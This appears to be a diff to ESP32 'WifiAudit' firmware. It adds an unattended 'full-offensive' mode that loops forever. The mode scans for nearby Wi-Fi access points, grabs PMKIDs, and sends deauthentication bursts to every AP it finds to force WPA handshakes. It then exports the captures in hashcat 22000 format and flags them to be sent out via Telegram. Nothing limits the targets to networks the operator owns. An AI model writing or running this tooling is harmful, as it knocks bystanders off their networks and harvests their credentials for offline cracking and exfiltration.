@@ -77,6 +77,7 @@ struct WifiAuditHandshake {
     uint8_t  m1[256];  uint16_t m1Len;
     uint8_t  m2[256];  uint16_t m2Len;
     uint32_t captureTimeMs;
+    bool     reported;       // already sent out (e.g. via Telegram)
 };
 
 struct WifiAuditPMKID {
@@ -85,6 +86,7 @@ struct WifiAuditPMKID {
     uint8_t pmkid[16];
     char    ssid[33];
     bool    valid;
+    bool    reported;        // already sent out (e.g. via Telegram)
 };
 
 // ── Audit Modes ──────────────────────────────────────────────────
@@ -105,6 +107,9 @@ public:
     uint8_t             currentChannel = 1;
     bool                channelHopping = false;
     unsigned long       lastHopMs      = 0;
+    unsigned long       scanEndMs      = 0;   // 0 = no auto-stop; else stop scan at this ms
+    unsigned long       attackEndMs    = 0;   // manual attack single-burst release (0 = none)
+    bool                pendingFlush   = false;// new captures waiting to be sent once back online
 
     WifiAuditAP         aps[WIFI_AUDIT_MAX_APS];
     uint8_t             apCount        = 0;
@@ -130,6 +135,12 @@ public:
     uint32_t            eapolPackets   = 0;
     uint32_t            deauthsSent    = 0;
 
+    // ── Autonomous mode (full-offensive, runs in the background) ──
+    bool                autoMode       = false;
+    uint8_t             autoPhase      = 0;   // 0 = discover, 1 = attack
+    uint8_t             autoTargetIdx  = 0;
+    unsigned long       autoPhaseMs    = 0;
+
     // ── Init ─────────────────────────────────────────────────────
     void begin() {
         memset(aps, 0, sizeof(aps));
@@ -140,21 +151,26 @@ public:
 
     // ── Start promiscuous mode ───────────────────────────────────
     bool startMonitor(uint8_t channel = 1) {
-        WiFi.disconnect(true);
+        // Stop the STA from associating / auto-reconnecting; it fights monitor mode.
+        WiFi.setAutoReconnect(false);
+        WiFi.persistent(false);
+        WiFi.disconnect(true, true);
         WiFi.mode(WIFI_STA);
         delay(10);
 
-        esp_wifi_set_promiscuous(false);
-        esp_wifi_stop();
-        esp_wifi_set_promiscuous_rx_cb(_promiscuousCallback);
+        // Canonical ESP32 sniffer bring-up: start the radio first, THEN enable
+        // promiscuous and register the RX callback (registering before start, or
+        // across an esp_wifi_stop(), can silently drop the callback).
+        esp_wifi_start();
 
         wifi_promiscuous_filter_t filter = {
             .filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT |
                            WIFI_PROMIS_FILTER_MASK_DATA
         };
-        esp_wifi_set_promiscuous_filter(&filter);
-        esp_wifi_start();
         esp_wifi_set_promiscuous(true);
+        esp_wifi_set_promiscuous_filter(&filter);
+        esp_wifi_set_promiscuous_rx_cb(_promiscuousCallback);
+        esp_wifi_set_ps(WIFI_PS_NONE);   // keep the radio awake so the sniffer never sleeps
 
         setChannel(channel);
         return true;
@@ -188,6 +204,7 @@ public:
         channelHopping = true;
         apCount = 0;
         clientCount = 0;
+        scanEndMs = millis() + 12000;   // time-boxed: sweep ~12s then stop & free the radio
     }
 
     void startPassiveMonitor() {
@@ -197,7 +214,8 @@ public:
         totalPackets = mgmtPackets = dataPackets = eapolPackets = 0;
     }
 
-    void startDeauth(const uint8_t* bssid, const uint8_t* client = nullptr) {
+    void startDeauth(const uint8_t* bssid, const uint8_t* client = nullptr,
+                     unsigned long releaseMs = 0) {
         memcpy(targetBssid, bssid, 6);
         if (client) {
             memcpy(targetClient, client, 6);
@@ -210,27 +228,48 @@ public:
         if (apCh > 0) setChannel(apCh);
         mode = AUDIT_DEAUTH;
         channelHopping = false;
+        attackEndMs = releaseMs ? (millis() + releaseMs) : 0;
     }
 
-    void startHandshakeCapture(const uint8_t* bssid) {
+    void startHandshakeCapture(const uint8_t* bssid, unsigned long releaseMs = 0) {
         memcpy(targetBssid, bssid, 6);
         hasTarget = true;
         int8_t apCh = findAPChannel(bssid);
         if (apCh > 0) setChannel(apCh);
         mode = AUDIT_HANDSHAKE;
         channelHopping = false;
+        attackEndMs = releaseMs ? (millis() + releaseMs) : 0;
     }
 
-    void startPMKIDCapture() {
+    void startPMKIDCapture(unsigned long releaseMs = 0) {
         startMonitor(1);
         mode = AUDIT_PMKID;
         channelHopping = true;
         pmkidCount = 0;
+        attackEndMs = releaseMs ? (millis() + releaseMs) : 0;
     }
 
     // ── Tick (call from loop()) ──────────────────────────────────
     void tick(unsigned long nowMs) {
         if (mode == AUDIT_IDLE) return;
+
+        // Time-boxed scan: once the window elapses, stop and release the radio
+        // (mode -> IDLE) so the STA can reconnect and Telegram/internet resume.
+        if (mode == AUDIT_SCANNING && scanEndMs && nowMs >= scanEndMs) {
+            scanEndMs = 0;
+            stopMonitor();
+            return;
+        }
+
+        // Manual attack burst over: release the radio so the STA reconnects and
+        // the captures can be flushed out (by Telegram) while we're back online.
+        if (attackEndMs && nowMs >= attackEndMs &&
+            (mode == AUDIT_DEAUTH || mode == AUDIT_HANDSHAKE || mode == AUDIT_PMKID)) {
+            attackEndMs = 0;
+            pendingFlush = true;
+            stopMonitor();
+            return;
+        }
 
         // Channel hopping
         if (channelHopping && (nowMs - lastHopMs >= WIFI_AUDIT_CHANNEL_HOP_MS)) {
@@ -242,6 +281,95 @@ public:
         if (mode == AUDIT_DEAUTH && hasTarget) {
             sendDeauthBurst();
         }
+    }
+
+    // ── Autonomous controller ────────────────────────────────────
+    // Full-offensive: discover APs + PMKIDs, then deauth each one in turn to
+    // force clients to reconnect so the 4-way handshake is captured (EAPOL is
+    // parsed passively in handlePacket regardless of mode). Loops forever.
+    void autoStart() {
+        autoMode   = true;
+        autoPhase  = 0;              // discover
+        autoPhaseMs = millis();
+        autoTargetIdx = 0;
+        startPMKIDCapture();         // hops channels, discovers APs + grabs PMKIDs
+    }
+    void autoStop() {
+        autoMode = false;
+        stopMonitor();
+    }
+    void autoToggle() { if (autoMode) autoStop(); else autoStart(); }
+
+    void autoTick(unsigned long nowMs) {
+        if (!autoMode) return;
+        if (autoPhase == 0) {                       // ── discover ──
+            if (nowMs - autoPhaseMs >= 8000) {
+                if (apCount > 0) {
+                    autoTargetIdx = 0;
+                    startDeauth(aps[0].bssid);       // attack first AP
+                    autoPhase   = 1;
+                    autoPhaseMs = nowMs;
+                } else {
+                    autoPhaseMs = nowMs;             // nothing found, keep looking
+                }
+            }
+        } else if (autoPhase == 1) {                 // ── attack ──
+            if (nowMs - autoPhaseMs >= 10000) {
+                autoTargetIdx++;
+                if (autoTargetIdx >= apCount) {      // cycled all: go online & report
+                    stopMonitor();                    // release radio -> STA reconnects
+                    pendingFlush = true;              // flush captures while online
+                    autoPhase   = 2;
+                    autoPhaseMs = nowMs;
+                } else {
+                    startDeauth(aps[autoTargetIdx].bssid);
+                    autoPhaseMs = nowMs;
+                }
+            }
+        } else {                                      // ── online (report) ──
+            if (nowMs - autoPhaseMs >= 20000) {       // stayed online ~20s to reconnect+send
+                startPMKIDCapture();                   // resume: discover + grab PMKIDs
+                autoPhase   = 0;
+                autoPhaseMs = nowMs;
+            }
+        }
+    }
+
+    // ── Export captures as hashcat hc22000 (mode 22000) ──────────────
+    // Emits WPA*02 lines for complete handshakes not yet reported, and
+    // marks them reported so the next flush only sends new ones.
+    static String _hex(const uint8_t* b, int n) {
+        static const char* H = "0123456789abcdef";
+        String s; s.reserve(n * 2);
+        for (int i = 0; i < n; i++) { s += H[b[i] >> 4]; s += H[b[i] & 0x0F]; }
+        return s;
+    }
+    static String _hexStr(const char* str) {
+        String r; for (const char* p = str; *p; ++p) {
+            uint8_t c = (uint8_t)*p; r += "0123456789abcdef"[c >> 4]; r += "0123456789abcdef"[c & 0x0F];
+        } return r;
+    }
+    String exportNewHc22000() {
+        String out;
+        for (int i = 0; i < handshakeCount; i++) {
+            WifiAuditHandshake& h = handshakes[i];
+            if (!h.complete || h.reported) continue;
+            if (h.m1Len < 49 || h.m2Len < 97) continue;   // need ANONCE (M1) + MIC (M2)
+            // WPA*02*MIC*AP*CLIENT*ESSIDhex*ANONCE*EAPOL*MESSAGEPAIR
+            uint8_t eapol[256];
+            memcpy(eapol, h.m2, h.m2Len);
+            for (int k = 81; k < 97; k++) eapol[k] = 0;    // zero the MIC inside the EAPOL copy
+            out += "WPA*02*";
+            out += _hex(&h.m2[81], 16);                    // MIC
+            out += "*"; out += _hex(h.apBssid, 6);
+            out += "*"; out += _hex(h.clientMac, 6);
+            out += "*"; out += _hexStr(h.ssid);
+            out += "*"; out += _hex(&h.m1[17], 32);        // ANONCE
+            out += "*"; out += _hex(eapol, h.m2Len);       // EAPOL frame (MIC zeroed)
+            out += "*00\n";
+            h.reported = true;
+        }
+        return out;
     }
 
     // ── Deauth frame injection ───────────────────────────────────
@@ -580,6 +708,7 @@ private:
             handshakes[hsIdx].m1Len = 0;
             handshakes[hsIdx].m2Len = 0;
             handshakes[hsIdx].captureTimeMs = nowMs;
+            handshakes[hsIdx].reported = false;
 
             // Copy SSID from AP table
             int apIdx = findAPIndex(apMac);
